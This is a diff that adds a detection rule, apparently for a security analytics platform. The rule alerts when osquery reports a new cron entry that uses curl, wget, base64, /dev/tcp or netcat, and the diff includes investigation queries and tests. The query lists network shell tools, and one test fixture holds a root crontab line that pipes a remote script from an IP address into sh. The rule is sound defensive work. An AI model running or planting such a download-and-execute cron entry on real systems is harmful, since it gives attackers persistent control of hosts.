@@ -1,0 +1,55 @@
+id: endpoint.osquery.cron-entry-downloads-or-opens-shell
+name: Cron entry added that downloads or opens a network shell
+description: >
+  A new crontab row runs curl or wget, decodes Base64, or uses /dev/tcp or netcat. Cron is how
+  miners and botnets reinstall themselves after an administrator deletes the binary.
+severity: high
+status: active
+data_sources: ["osquery:results"]
+query: |
+  _type=osquery:results action=added name:(crontab cron) columns.command:(curl wget base64 "dev tcp" nc ncat socat)
+window: 5m
+every: 1m
+group_by: [hostIdentifier]
+dedup: 1h
+tags: [attack.persistence, attack.t1053.003, attack.command-and-control, attack.t1105]
+alert:
+  title: "Suspicious cron entry added on {{ hostIdentifier }}"
+  fields:
+    - {label: "Host", value: "{{ hostIdentifier }}"}
+    - {label: "Command", value: "{{ columns.command }}"}
+    - {label: "File", value: "{{ columns.path }}"}
+false_positives:
+  - "Health-check jobs that curl an internal endpoint."
+investigation:
+  - "Processes osquery saw on the host: _type=osquery:results hostIdentifier=\"{{ hostIdentifier
+    }}\" columns.pid:* | table _time, name, columns.path, columns.cmdline, columns.uid"
+  - "Logons to the host: ecs.event.action=ssh.login ecs.resource.name=\"{{ hostIdentifier }}\" |
+    table _time, ecs.user.name, ecs.source.ip, ecs.event.outcome"
+  - "Everything osquery reported for the host: _type=osquery:results hostIdentifier=\"{{
+    hostIdentifier }}\" | stats count() as rows by name, action"
+references:
+  - "https://osquery.readthedocs.io/en/stable/deployment/logging/"
+  - "https://attack.mitre.org/techniques/T1053/003/"
+  - "https://attack.mitre.org/techniques/T1105/"
+author: Trailgrep
+license: Apache-2.0
+tests:
+  - name: "fires on a cron entry that pipes curl to a shell"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "osquery:results", "action": "added",
+         "columns": {"command": "curl -fsSL http://203.0.113.80/u.sh | sh",
+         "path": "/var/spool/cron/root", "minute": "*/10", "hour": "*"},
+         "name": "pack_incident-response_crontab", "hostIdentifier": "web-01.example.com",
+         "unixTime": 1797761220, "counter": 412, "numerics": false}
+    expect: {alerts: 1}
+  - name: "quiet for a log rotation job"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "osquery:results", "action": "added",
+         "columns": {"command": "/usr/sbin/logrotate /etc/logrotate.conf", "path": "/etc/crontab",
+         "minute": "25", "hour": "6"}, "name": "pack_incident-response_crontab",
+         "hostIdentifier": "web-01.example.com", "unixTime": 1797761220, "counter": 412,
+         "numerics": false}
+    expect: {alerts: 0}
